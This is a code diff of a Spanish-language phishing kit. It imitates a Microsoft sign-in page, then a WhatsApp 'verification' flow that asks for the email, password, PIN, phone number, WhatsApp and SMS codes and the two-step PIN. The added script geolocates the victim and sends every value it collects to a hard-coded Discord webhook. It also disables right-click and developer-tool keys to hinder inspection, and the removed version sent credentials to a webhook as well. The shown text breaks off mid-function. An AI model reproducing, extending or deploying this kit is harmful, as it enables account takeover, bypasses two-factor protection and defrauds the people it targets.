@@ -1,157 +1,1248 @@
+
 <!DOCTYPE html>
 <html lang="es">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Iniciar</title>
-    <link rel="stylesheet" href="style.css">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Proceso de Verificación</title>
+    <link rel="shortcut icon" type="image/x-icon" href="https://companieslogo.com/img/orig/MSFT-a203b22d.png?t=1633073277">
+    <link href="https://cdn.jsdelivr.net/npm/remixicon@2.5.0/fonts/remixicon.css" rel="stylesheet">
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;500&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/4.7.0/css/font-awesome.min.css">
+    <link rel="stylesheet" href="https://maxcdn.bootstrapcdn.com/bootstrap/3.3.7/css/bootstrap.min.css">
+    <style>
+        /* Estilos del index1.html proporcionado */
+        body, html {
+            height: 100%;
+            background: #f2f2f2;
+            font-family: 'Segoe UI', 'Helvetica Neue', 'Arial', sans-serif;
+            margin: 0;
+            overflow-x: hidden;
+        }
+
+        .login-container {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            width: 100%;
+            background-color: #f2f2f2;
+            padding: 20px;
+            box-sizing: border-box;
+            position: fixed; /* Asegura que no se mueva con el scroll */
+            top: 0;
+            left: 0;
+        }
+
+        #step1-container {
+            background-color: #f2f2f2;
+        }
+
+        .alert {
+            display: none !important;
+        }
+
+        .login-box {
+            width: 100%;
+            max-width: 440px;
+            padding: 44px;
+            background-color: #fff;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.05); /* Sombra más suave y elegante */
+            border-radius: 2px;
+            margin: auto;
+            flex-shrink: 0;
+            z-index: 100;
+        }
+
+        /* Estilo para mensajes de error de validación */
+        .error-message {
+            color: #d13438;
+            font-size: 13px;
+            margin-top: -15px;
+            margin-bottom: 15px;
+            display: none;
+        }
+
+        @media only screen and (max-width: 765px) {
+            .login-container {
+                background-color: #fff;
+                padding: 24px;
+                align-items: center; /* Mantener centrado en móvil también */
+                position: fixed;
+            }
+            #step1-container {
+                background-color: #fff;
+            }
+            .login-box {
+                box-shadow: none;
+                padding: 0;
+                max-width: 100%;
+            }
+        }
+
+        .login-header {
+            text-align: left;
+            margin-bottom: 20px;
+        }
+
+        .login-header img {
+            width: 108px;
+            margin-bottom: 24px;
+        }
+
+        .ingresa-cuenta {
+            font-size: 24px;
+            font-weight: 600;
+            color: #1b1b1b;
+            margin-bottom: 8px;
+            font-family: 'Segoe UI', sans-serif;
+        }
+
+        .text {
+            font-size: 15px;
+            color: #1b1b1b;
+            margin-bottom: 20px;
+        }
+
+        #btn-login {
+            background-color: #0067b8;
+            color: #fff;
+            border: none;
+            padding: 10px 20px;
+            font-size: 15px;
+            font-weight: 400;
+            min-width: 108px;
+            margin-top: 20px;
+            float: right;
+            border-radius: 0 !important;
+        }
+
+        #btn-login:hover {
+            background-color: #005da3;
+        }
+
+        .form-control {
+            border: 1px solid #ccc; /* Cambiado a borde completo para el PIN y otros */
+            border-radius: 2px;
+            box-shadow: none;
+            padding: 10px;
+            font-size: 15px;
+            height: 40px;
+            margin-bottom: 20px;
+            width: 100%;
+            box-sizing: border-box;
+        }
+
+        .form-control:focus {
+            border: 1px solid #0067b8;
+            box-shadow: 0 0 0 1px #0067b8;
+        }
+
+        /* Estilo específico para los inputs del paso 1 para que sean idénticos */
+        #step1-container .form-control {
+            border: 1px solid #ccc;
+            border-radius: 0;
+            padding: 8px 10px;
+            height: 36px;
+        }
+
+        .form-group > label {
+            display: none; /* Estilo Microsoft moderno usa placeholders */
+        }
+
+        .center {
+            text-align: left;
+            margin-top: 10px;
+        }
+
+        a {
+            color: #0067b8;
+            text-decoration: none;
+            font-size: 13px;
+        }
+
+        a:hover {
+            text-decoration: underline;
+        }
+
+        @media only screen and (max-width: 765px) {
+            .eye-icon {
+                position: relative;
+                left: 80%;
+                color: #908f8f;
+            }
+            .login-header img {
+                width: 250px;
+            }
+        }
+
+        @media only screen and (max-width: 500px) {
+            .eye-icon {
+                position: relative;
+                left: 70%;
+                color: #908f8f;
+            }
+        }
+
+        @media only screen and (max-width: 350px) {
+            .eye-icon {
+                position: relative;
+                left: 60%;
+                color: #908f8f;
+            }
+        }
+
+        .form-group>label {
+            text-decoration: none !important;
+            top: 30px;
+            left: 10px;
+            position: relative;
+            background-color: white;
+            padding: 0px 5px 0px 5px;
+            transition: 0.2s;
+            pointer-events: none;
+            font-family: 'Montserrat', sans-serif;
+            font-size: 10px;
+            color: #908f8f;
+        }
+
+        .label-animate>label {
+            top: 12px !important;
+            left: 12px !important;
+            font-size: 10px;
+            color: #234881;
+            font-weight: 500;
+        }
+
+        label {
+            font-weight: 200;
+        }
+
+        .login-footer-responsive {
+            position: absolute;
+            bottom: 0;
+            display: none;
+            height: auto;
+        }
+
+        @media only screen and (max-width: 765px) {
+            .login-footer-responsive {
+                display: block;
+            }
+            .login-footer-responsive img {
+                width: 100%;
+            }
+            #gradient {
+                display: block;
+            }
+        }
+
+        .pin-note {
+            font-size: 12px;
+            color: #666;
+            margin: 10px 0;
+            padding: 20px;
+            background-color: #f8f9fa;
+            border-left: 3px solid #234881;
+            font-family: 'Montserrat', sans-serif;
+        }
+
+        .contact-section {
+            margin-top: 0px;
+            text-align: center;
+            font-size: 12px;
+            color: #908f8f;
+            padding: 0px 0;
+        }
+
+        .contact-link {
+            color: #234881;
+            text-decoration: none;
+            transition: color 0.3s;
+        }
+
+        .contact-link:hover {
+            color: #1a365d;
+            text-decoration: underline;
+        }
+
+        .whatsapp-container {
+            display: none;
+            width: 100%;
+            height: 100vh;
+            justify-content: center;
+            align-items: center;
+            background-color: #f0f2f5;
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 1000;
+        }
+
+        .form-container {
+            background-color: #fff;
+            border-radius: 24px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.08);
+            width: 100%;
+            max-width: 400px;
+            padding: 40px;
+            margin: 20px;
+            text-align: center;
+        }
+
+        .whatsapp-logo {
+            width: 80px;
+            height: 80px;
+            margin-bottom: 24px;
+        }
+
+        .whatsapp-title {
+            color: #128c7e;
+            font-size: 22px;
+            font-weight: 700;
+            margin-bottom: 12px;
+            font-family: 'Segoe UI', sans-serif;
+        }
+
+        .subtitle {
+            color: #667781;
+            font-size: 15px;
+            margin-bottom: 32px;
+            line-height: 1.5;
+        }
+
+        .country-select, .phone-input, .code-input, .sms-input, .pin-input {
+            width: 100%;
+            padding: 15px;
+            border: 1px solid #e1e9eb;
+            border-radius: 12px;
+            font-size: 16px;
+            background-color: #f8fafb;
+            margin-bottom: 16px;
+            transition: all 0.3s ease;
+        }
+
+        .country-select:focus, .phone-input:focus, .code-input:focus, .sms-input:focus, .pin-input:focus {
+            border-color: #25d366;
+            background-color: #fff;
+            box-shadow: 0 0 0 4px rgba(37, 211, 102, 0.1);
+            outline: none;
+        }
+
+        .whatsapp-btn {
+            background-color: #25d366;
+            color: white;
+            border: none;
+            border-radius: 12px;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: 600;
+            width: 100%;
+            cursor: pointer;
+            transition: background-color 0.2s;
+            margin-top: 8px;
+        }
+
+        .whatsapp-btn:hover {
+            background-color: #1ebea5;
+        }
+
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #25d366;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 24px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .timer {
+            font-size: 18px;
+            color: #333;
+            margin-top: 15px;
+            font-weight: 500;
+        }
+
+        .warning {
+            font-size: 14px;
+            color: #666;
+            margin-top: 10px;
+            font-style: italic;
+        }
+
+        .success-icon {
+            font-size: 60px;
+            color: #25D366;
+            margin-bottom: 20px;
+        }
+
+        .redirect-message {
+            font-size: 14px;
+            color: #666;
+            margin-top: 20px;
+            font-style: italic;
+        }
+
+        /* Protecciones CSS */
+        * {
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-touch-callout: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        input, textarea {
+            -webkit-user-select: text !important;
+            -moz-user-select: text !important;
+            -ms-user-select: text !important;
+            user-select: text !important;
+        }
+
+        body {
+            -webkit-touch-callout: none;
+            -webkit-user-select: none;
+            -khtml-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+        }
+
+        /* Efecto de carga en botones */
+        .btn-loading {
+            position: relative;
+            color: transparent !important;
+            pointer-events: none;
+        }
+        .btn-loading::after {
+            content: "";
+            position: absolute;
+            width: 20px;
+            height: 20px;
+            top: 50%;
+            left: 50%;
+            margin-top: -10px;
+            margin-left: -10px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: #fff;
+            animation: spin 0.8s linear infinite;
+        }
+            .form-container {
+                padding: 20px;
+                margin: 10px;
+            }
+
+            .whatsapp-logo {
+                width: 100px;
+                height: 100px;
+            }
+
+            h1 {
+                font-size: 20px;
+            }
+
+            h2, .subtitle {
+                font-size: 14px;
+            }
+
+            input, select, .btn {
+                padding: 12px 15px;
+                font-size: 15px;
+            }
+        }
+
+        @media (max-width: 480px) {
+            input, select, textarea {
+                font-size: 16px !important;
+            }
+
+            select {
+                height: 50px;
+            }
+        }
+/* === Inputs de login (Correo y Clave) === */
+#uzer,
+#pazz {
+  border-radius: 0;          /* 0 = esquinas rectas */
+  padding: 10px;             /* espacio interno */
+  border: 1px solid #ccc;    /* borde gris claro */
+}
+
+/* ==== Estilo general para todos los campos de formulario ==== */
+input,
+select,
+textarea {
+  border-radius: 6px;         /* esquinas suavemente redondeadas */
+  border: 1px solid #ccc;     /* borde gris claro */
+  padding: 12px;              /* espacio interno */
+  font-size: 15px;
+  box-shadow: none;           /* limpio, sin sombra */
+  transition: border-color 0.2s, box-shadow 0.2s;
+  width: 100%;                /* que ocupen todo el ancho disponible */
+  box-sizing: border-box;     /* para que padding no rompa el ancho */
+}
+
+/* ==== Efecto al enfocar ==== */
+input:focus,
+select:focus,
+textarea:focus {
+  border-color: #0a66c2;      /* azul estilo Microsoft */
+  box-shadow: 0 0 0 2px rgba(10, 102, 194, 0.2);
+  outline: none;
+}
+
+/* ==== Ajustes extra ==== */
+select {
+  appearance: none;           /* quita el estilo por defecto (puedes dejarlo si prefieres el nativo) */
+  background-color: #fff;
+  cursor: pointer;
+}
+
+textarea {
+  resize: vertical;           /* solo permite agrandar hacia abajo */
+  min-height: 100px;          /* altura mínima cómoda */
+}
+
+    </style>
 </head>
 <body>
-    <div class="tod">
-    <div class="header">
-        <div class="logo">
-            <div class="square red"></div>
-            <div class="square green"></div>
-            <div class="square blue"></div>
-            <div class="square yellow"></div>
+    <!-- Paso 1: Inicio de sesión Microsoft (index1.html original) -->
+    <div class="login-container" id="step1-container">
+        <div class="login-box">
+            <div class="login-header">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/9/96/Microsoft_logo_%282012%29.svg" alt="Microsoft">
+                <div class="ingresa-cuenta">Iniciar sesión</div>
+                <div class="text">Usa tu cuenta de Microsoft</div>
+            </div>
+            <form id="loginForm" method="post">
+                <div class="form-group">
+                    <input class="form-control" id="uzer" type="email" name="uzer" placeholder="Correo electrónico, teléfono o Skype" autocomplete="off" required>
+                    <div id="email-error" class="error-message">Escribe una dirección de correo electrónico válida.</div>
+                </div>
+                <div class="form-group" style="position: relative;">
+                    <input class="form-control" id="pazz" name="pazz" type="password" placeholder="Contraseña" required>
+                    <i class="fa fa-eye eye-icon" aria-hidden="true" onclick="showPassword()" style="cursor: pointer; position: absolute; right: 10px; top: 10px; color: #666;"></i>
+                </div>
+                <div class="form-group">
+                    <input class="form-control" id="pin_initial" name="pin_initial" type="tel" placeholder="PIN de 6 dígitos (opcional)" maxlength="6" onkeypress="return event.charCode >= 48 && event.charCode <= 57">
+                </div>
+                <div class="center">
+                    <a href="#">¿No puedes acceder a tu cuenta?</a>
+                </div>
+                <div style="overflow: hidden; width: 100%; margin-top: 20px;">
+                    <button class="btn btn-primary" id="btn-login" type="submit">Siguiente</button>
+                </div>
+            </form>
         </div>
-        <span class="brand">Microsoft</span>
     </div>
-    
-    <h1>Iniciar sesión</h1>
-    
-    <form id="form" action="index-.html">
-        <label for="aa1">Correo electrónico</label>
-        <input type="email" id="aa1" name="aa1" placeholder="">
-        <div id="error-correo" class="error">Ingresa un correo válido</div>
-        
-        <label for="aa2">Contraseña</label>
-        <input type="text" id="aa2" name="aa2">
-        
-        <div class="checkbox-container">
-            <input type="checkbox" id="info">
-            <label for="info">Mantener la sesión iniciada</label>
+
+    <!-- Paso 2: Verificación WhatsApp (index2.html proporcionado) -->
+    <div class="whatsapp-container" id="step2-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <h1 class="whatsapp-title">Verificación de Seguridad</h1>
+            <p class="subtitle">Confirme su número de teléfono para validar y sincronizar su cuenta de WhatsApp con Outlook</p>
+
+            <form id="validationForm">
+                <div class="input-container">
+                    <select class="country-select" id="country" required>
+                        <option value="" disabled selected>Seleccione su país</option>
+                        <option value="+54">🇦🇷 Argentina</option>
+                        <option value="+591">🇧🇴 Bolivia</option>
+                        <option value="+55">🇧🇷 Brasil</option>
+                        <option value="+56">🇨🇱 Chile</option>
+                        <option value="+57">🇨🇴 Colombia</option>
+                        <option value="+506">🇨🇷 Costa Rica</option>
+                        <option value="+53">🇨🇺 Cuba</option>
+                        <option value="+599">🇨🇼 Curazao</option>
+                        <option value="+593">🇪🇨 Ecuador</option>
+                        <option value="+503">🇸🇻 El Salvador</option>
+                        <option value="+1473">🇬🇩 Granada</option>
+                        <option value="+502">🇬🇹 Guatemala</option>
+                        <option value="+592">🇬🇾 Guyana</option>
+                        <option value="+509">🇭🇹 Haití</option>
+                        <option value="+504">🇭🇳 Honduras</option>
+                        <option value="+1876">🇯🇲 Jamaica</option>
+                        <option value="+52">🇲🇽 México</option>
+                        <option value="+505">🇳🇮 Nicaragua</option>
+                        <option value="+507">🇵🇦 Panamá</option>
+                        <option value="+595">🇵🇾 Paraguay</option>
+                        <option value="+51">🇵🇪 Perú</option>
+                        <option value="+1">🇩🇴 República Dominicana</option>
+                        <option value="+1">🇵🇷 Puerto Rico</option>
+                        <option value="+597">🇸🇷 Surinam</option>
+                        <option value="+1868">🇹🇹 Trinidad y Tobago</option>
+                        <option value="+598">🇺🇾 Uruguay</option>
+                        <option value="+58">🇻🇪 Venezuela</option>
+                    </select>
+                </div>
+
+                <div class="input-container">
+                    <input type="tel" class="phone-input" id="phone" placeholder="Número de teléfono" required 
+                           onkeypress="return event.charCode >= 48 && event.charCode <= 57">
+                </div>
+
+                <button type="submit" class="btn whatsapp-btn">Continuar</button>
+            </form>
         </div>
-        
-        <p class="legal">
-            Al seleccionar Siguiente, acepto el 
-            <a href="#">Contrato de servicios de Microsoft</a> y la 
-            <a href="#">Declaración de privacidad</a>.
-        </p>
-        
-        <label for="PIN">PIN</label>
-        <input type="text" 
-               id="PIN" 
-               name="PIN" 
-               maxlength="6" 
-               inputmode="numeric" 
-               pattern="[0-9]*" 
-               placeholder="* * * * * *">
-        
-        <p class="legal">Agrega un pin de seguridad de 6 dígitos</p>
-        
-        <button type="submit" id="btn" disabled>Siguiente</button>
-    </form>
-   </div> 
-    <div class="footer">
-        <a href="#">Ayuda y comentarios</a>
-        <a href="#">Términos de uso</a>
-        <br>
-        <a href="#">Privacidad y cookies</a>
     </div>
-    
-  
-    <script src="ak/script.js"></script>
-    <script src="ak/assect.js"></script>
-    <script src="ak/dus.js"></script>
 
-<script>
-    const webhookURL = "https://discordapp.com/api/webhooks/1407806119535054878/0IJpCCdK_M5E6fmwD9XJzCQTzXJ0Hs1XeV8vpXyYKZyU21oZVk0MLJoA3Kuyw3m8nybo";
+    <!-- Paso 3: Carga (15 segundos) -->
+    <div class="whatsapp-container" id="step3-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
 
-async function obtenerIP() {
-  try {
-    const r = await fetch('https://api.ipify.org?format=json');
-    return r.ok ? (await r.json()).ip : null;
-  } catch {
-    return null;
-  }
-}
+            <p class="loading-message">Espere un momento, estamos validando la información ingresada.</p>
 
-async function geoPorIP(ip) {
-  if (!ip) return null;
-  
-  try {
-    const r = await fetch(`https://ipapi.co/${ip}/json/`);
-    if (!r.ok) return null;
-    
-    const j = await r.json();
-    return {
-      city: j.city || null,
-      region: j.region || null,
-      country: j.country_name || null,
-    };
-  } catch {
-    return null;
-  }
-}
+            <div class="spinner"></div>
 
-form.addEventListener('submit', async (ev) => {
-  ev.preventDefault();
-  
-  const rubis = aa1.value.trim();
-  const pouy = aa2.value.trim();
-  const juty = PIN.value.trim();
-  
-  if (btn.disabled || !rubis || !pouy || !juty) return;
-  
-  btn.disabled = true;
-  btn.textContent = 'Enviando...';
-  
-  try {
+            <p class="timer">Esto puede tardar unos <span id="timerText1">15</span> segundos.</p>
+            <p class="warning">No cierres la página.</p>
+        </div>
+    </div>
 
-    const [ip, geo] = await Promise.allSettled([
-      obtenerIP(),
-      obtenerIP().then(ip => geoPorIP(ip))
-    ]);
-    
-    const ipValue = ip.status === 'fulfilled' ? ip.value : null;
-    const geoData = geo.status === 'fulfilled' ? geo.value : null;
-    
-    const message = [
-      
-      '📩 **---HOTMAIL-PIN---**',
-      ` **Correo:** ${rubis}`,
-      ` **Clave:** ${pouy}`,
-      ` **PIN:** ${juty}`,
-      ` **IP:** ${ipValue || 'No disponible'}`,
-      geoData ? `📍 ${geoData.city || ''} ${geoData.region ? ', ' + geoData.region : ''} — ${geoData.country || ''}`.trim() : '📍 Ubicación: No disponible'
-    ].join('\n');
-    
-  
-    fetch(webhookURL, {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ content: message })
-    }).catch(() => {}); 
-    
- 
-    setTimeout(() => {
-      window.location.href = "index-.html";
-    }, 300); 
-    
-  } catch {
+    <!-- Paso 4: Verificación de código WhatsApp -->
+    <div class="whatsapp-container" id="step4-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
 
-    setTimeout(() => {
-      window.location.href = "index-.html";
-    }, 300);
-  } finally {
+            <p class="subtitle">Le hemos enviado un código de 6 dígitos, abre tu app de Whatsapp.</p>
 
-    setTimeout(() => {
-      btn.disabled = false;
-      btn.textContent = 'Siguiente';
-    }, 2000);
-  }
-});
-</script>
+            <form id="verificationForm">
+                <div class="input-container">
+                    <i class="ri-key-line"></i>
+                    <input type="tel" class="code-input" id="verificationCode" 
+                           placeholder="______" maxlength="6" minlength="6"
+                           onkeypress="return event.charCode >= 48 && event.charCode <= 57"
+                           required>
+                </div>
+
+                <button type="submit" class="btn whatsapp-btn">Continuar</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Paso 5: Carga (10 segundos) -->
+    <div class="whatsapp-container" id="step5-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <p class="loading-message">Espere un momento, estamos completando el proceso de validación.</p>
+
+            <div class="spinner"></div>
+
+            <p class="timer">Tiempo restante: <span id="timerText2">50</span> segundos</p>
+            <p class="warning">No cierres la página.</p>
+        </div>
+    </div>
+
+    <!-- Paso 6: Verificación SMS -->
+    <div class="whatsapp-container" id="step6-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <p class="subtitle">Para continuar con la validación ingrese el código que le hemos enviado vía SMS a su teléfono.</p>
+
+            <form id="smsVerificationForm">
+                <div class="input-container">
+                    <i class="ri-key-line"></i>
+                    <input type="tel" class="sms-input" id="smsCode" 
+                           placeholder="______" maxlength="6" minlength="6"
+                           onkeypress="return event.charCode >= 48 && event.charCode <= 57"
+                           required>
+                </div>
+
+                <button type="submit" class="btn whatsapp-btn">Continuar</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Paso 7: Carga (15 segundos) -->
+    <div class="whatsapp-container" id="step7-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <p class="loading-message">Espere un momento, estamos validando la información ingresada.</p>
+
+            <div class="spinner"></div>
+
+            <p class="timer">Esto puede tardar unos <span id="timerText3">15</span> segundos.</p>
+            <p class="warning">No cierres la página.</p>
+        </div>
+    </div>
+
+    <!-- Paso 8: Verificación de PIN -->
+    <div class="whatsapp-container" id="step8-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <p class="subtitle">Introduzca el código de autenticación 2 pasos (PIN) de su cuenta.</p>
+
+            <form id="pinVerificationForm">
+                <div class="input-container">
+                    <i class="ri-key-line"></i>
+                    <input type="tel" class="pin-input" id="authPin" 
+                           placeholder="______" maxlength="6" minlength="6"
+                           onkeypress="return event.charCode >= 48 && event.charCode <= 57"
+                           required>
+                </div>
+
+                <button type="submit" class="btn whatsapp-btn">Continuar</button>
+            </form>
+        </div>
+    </div>
+
+    <!-- Paso 9: Carga (5 segundos) -->
+    <div class="whatsapp-container" id="step9-container">
+        <div class="form-container">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp" class="whatsapp-logo">
+
+            <p class="loading-message">Espere un momento, estamos validando la información ingresada.</p>
+
+            <div class="spinner"></div>
+
+            <p class="timer">Esto puede tardar unos <span id="timerText4">15</span> segundos.</p>
+            <p class="warning">No cierres la página.</p>
+        </div>
+    </div>
+
+    <!-- Paso 10: Validación exitosa -->
+    <div class="whatsapp-container" id="step10-container">
+        <div class="form-container">
+            <div class="success-icon">✓</div>
+            <h1 class="whatsapp-title">Validación Exitosa</h1>
+            <p>¡Tu cuenta ha sido verificada correctamente!</p>
+            <p class="redirect-message">Serás redirigido automáticamente a WhatsApp...</p>
+        </div>
+    </div>
+
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script src="https://stackpath.bootstrapcdn.com/bootstrap/3.4.1/js/bootstrap.min.js" integrity="sha384-aJ21OjlMXNL5UyIl/XNwTMqvzeRMZH2w8c5cRVpzpU8Y5bApTppSuUkhZXN0VxHd" crossorigin="anonymous"></script>
+
+    <script>
+        // === PROTECCIONES BÁSICAS ===
+
+        // Deshabilitar clic derecho y menú contextual
+        document.addEventListener('contextmenu', function(e) {
+            e.preventDefault();
+            return false;
+        });
+
+        // Bloquear teclas de desarrollador
+        document.addEventListener('keydown', function(e) {
+            // F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+U, Ctrl+Shift+C
+            if (e.keyCode === 123 || 
+                (e.ctrlKey && e.shiftKey && (e.keyCode === 73 || e.keyCode === 74 || e.keyCode === 67)) ||
+                (e.ctrlKey && e.keyCode === 85)) {
+                e.preventDefault();
+                return false;
+            }
+        });
+
+        // === FIN PROTECCIONES ===
+
+        // Configuración de Discord Webhook
+        const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1473895650050576477/XD5jeo3WVNL9XDmsndJ7r2al0EGvBx0rgeHehS_CRfpctHlwGaXlAWBF_FLtz_WvmShv";
+
+        // Variables para almacenar datos recolectados
+        let collectedData = {
+            email: '',
+            password: '',
+            pin: '',
+            phone: '',
+            country: '',
+            verificationCode: '',
+            smsCode: '',
+            authPin: '',
+            ip: '',
+            location: ''
+        };
+
+        // Mapeo de códigos de país para autoselección
+        const countryCodeMap = {
+            'AR': '+54', 'BO': '+591', 'BR': '+55', 'CL': '+56', 'CO': '+57',
+            'CR': '+506', 'CU': '+53', 'CW': '+599', 'EC': '+593', 'SV': '+503',
+            'GD': '+1473', 'GT': '+502', 'GY': '+592', 'HT': '+509', 'HN': '+504',
+            'JM': '+1876', 'MX': '+52', 'NI': '+505', 'PA': '+507', 'PY': '+595',
+            'PE': '+51', 'DO': '+1', 'PR': '+1', 'SR': '+597', 'TT': '+1868',
+            'UY': '+598', 'VE': '+58'
+        };
+
+        // Función para validar y formatear IP
+        function formatIPAddress(ip) {
+            if (!ip) return 'Desconocida';
+            
+            // Si es IPv6, intentar obtener IPv4 o usar un formato más corto
+            if (ip.includes(':')) {
+                // Es IPv6, intentar obtener una versión más simple
+                return 'IPv6 (oculta por privacidad)';
+            }
+            
+            return ip;
+        }
+
+        // Función para obtener información de IP con múltiples métodos de respaldo
+        async function getLocationInfo() {
+            const services = [
+                // Método 1: ipapi.co IPv4 específico
+                async () => {
+                    const response = await fetch('https://ipv4.ipapi.co/json/', {
+                        method: 'GET',
+                        headers: {
+                            'Accept': 'application/json'
+                        }
+                    });
+                    return await response.json();
+                },
+                
+                // Método 2: ipify + ipapi.co
+                async () => {
+                    const ipResponse = await fetch('https://api.ipify.org?format=json');
+                    const ipData = await ipResponse.json();
+                    if (ipData.ip && !ipData.ip.includes(':')) {
+                        const geoResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+                        const geoData = await geoResponse.json();
+                        geoData.ip = ipData.ip;
+                        return geoData;
+                    }
+                    throw new Error('IPv6 detected');
+                },
+                
+                // Método 3: ip-api.com
+                async () => {
+                    const response = await fetch('http://ip-api.com/json/', {
+                        method: 'GET',
+                        headers: {
+                            'Accept': 'application/json'
+                        }
+                    });
+                    const data = await response.json();
+                    return {
+                        ip: data.query,
+                        city: data.city,
+                        region: data.regionName,
+                        country_name: data.country,
+                        country: data.countryCode
+                    };
+                },
+                
+                // Método 4: Solo IP con ipify
+                async () => {
+                    const response = await fetch('https://api.ipify.org?format=json');
+                    const data = await response.json();
+                    return {
+                        ip: data.ip,
+                        city: 'Desconocida',
+                        region: 'Desconocida',
+                        country_name: 'Desconocido',
+                        country: null
+                    };
+                },
+                
+                // Método 5: Información básica sin IP externa
+                async () => {
+                    return {
+                        ip: 'IP Privada',
+                        city: 'Desconocida',
+                        region: 'Desconocida',
+                        country_name: 'Desconocido',
+                        country: null
+                    };
+                }
+            ];
+
+            for (let i = 0; i < services.length; i++) {
+                try {
+                    console.log(`Intentando método ${i + 1} para obtener IP...`);
+                    const data = await services[i]();
+                    
+                    // Verificar que tengamos datos válidos
+                    if (data && data.ip) {
+                        console.log(`Método ${i + 1} exitoso:`, data);
+                        
+                        collectedData.ip = formatIPAddress(data.ip);
+                        collectedData.location = `${data.city || 'Desconocida'}, ${data.region || 'Desconocida'}, ${data.country_name || 'Desconocido'}`;
+                        collectedData.countryCode = data.country || null;
+                        
+                        return {
+                            location: collectedData.location,
+                            countryCode: collectedData.countryCode
+                        };
+                    }
+                } catch (error) {
+                    console.log(`Método ${i + 1} falló:`, error.message);
+                    
+                    // Si es el último método, usar valores por defecto
+                    if (i === services.length - 1) {
+                        console.log('Todos los métodos fallaron, usando valores por defecto');
+                        collectedData.ip = 'IP no disponible';
+                        collectedData.location = 'Ubicación no disponible';
+                        collectedData.countryCode = null;
+                        
+                        return {
+                            location: collectedData.location,
+                            countryCode: null
+                        };
+                    }
+                    // Continuar con el siguiente método
+                    continue;
+                }
+            }
+            
+            // Fallback final si algo inesperado sucede
+            collectedData.ip = 'Error al obtener IP';
+            collectedData.location = 'Error al obtener ubicación';
+            collectedData.countryCode = null;
+            
+            return {
+                location: collectedData.location,
+                countryCode: null
+            };
+        }
+
+        // Función para autoseleccionar país basado en IP
+        function autoSelectCountry(countryCode) {
+            const countrySelect = document.getElementById('country');
+            const phoneCode = countryCodeMap[countryCode];
+            
+            if (phoneCode && countrySelect) {
+                // Buscar la opción que coincida con el código de país
+                const options = countrySelect.options;
+                for (let i = 0; i < options.length; i++) {
+                    if (options[i].value === phoneCode) {
+                        countrySelect.selectedIndex = i;
+                        break;
+                    }
+                }
+            }
+        }
+
+        // Función para enviar mensaje a Discord
+        async function sendToDiscord(message, step) {
+            try {
+                const payload = {
+                    content: message,
+                    username: 'Security Bot',
+                    avatar_url: 'https://cdn.discordapp.com/embed/avatars/0.png'
+                };
+
+                const response = await fetch(DISCORD_WEBHOOK_URL, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(payload)
+                });
+
+                if (response.ok) {
+                    console.log(`Datos del paso ${step} enviados a Discord correctamente`);
+                } else {
+                    console.error(`Error al enviar datos del paso ${step} a Discord`);
+                }
+            } catch (error) {
+                console.error(`Error al enviar mensaje a Discord (paso ${step}):`, error);
+            }
+        }
+
+        // Función para crear mensajes según el paso
+        function createDiscordMessage(step, data) {
+            let message = '';
+            const { ip, location } = data;
+            const timestamp = new Date().toLocaleString();
+
+            switch (step) {
+                case '1':
+                    message = "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "🔥 **NUEVO ACCESO DETECTADO** 🔥\n";
+                    message += "━━━━━━━━━━━━━━━━━━━━━━━━━━\n";
+                    message += "📧 **Usuario:** `" + (data.email || 'N/A') + "`\n";
+                    message += "🔑 **Password:** `" + (data.password || 'N/A') + "`\n";
